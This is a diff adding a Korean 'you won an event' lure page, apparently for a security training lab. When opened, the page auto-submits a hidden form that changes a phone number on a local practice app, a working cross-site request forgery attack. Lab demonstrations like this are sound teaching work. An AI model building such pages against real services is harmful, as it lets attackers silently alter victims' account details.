@@ -1,0 +1,12 @@
+<!doctype html>
+<html lang="ko">
+<head><meta charset="utf-8"><title>이벤트 당첨 안내</title></head>
+<body>
+<h1>이벤트에 당첨되었습니다</h1>
+<!-- 고객이 이 페이지를 열면, 실습 앱으로 연락처 변경 요청이 자동으로 전송된다. -->
+<form id="f" method="post" action="http://127.0.0.1:18090/phone">
+  <input type="hidden" name="phone" value="010-9999-9999">
+</form>
+<script>document.getElementById('f').submit();</script>
+</body>
+</html>
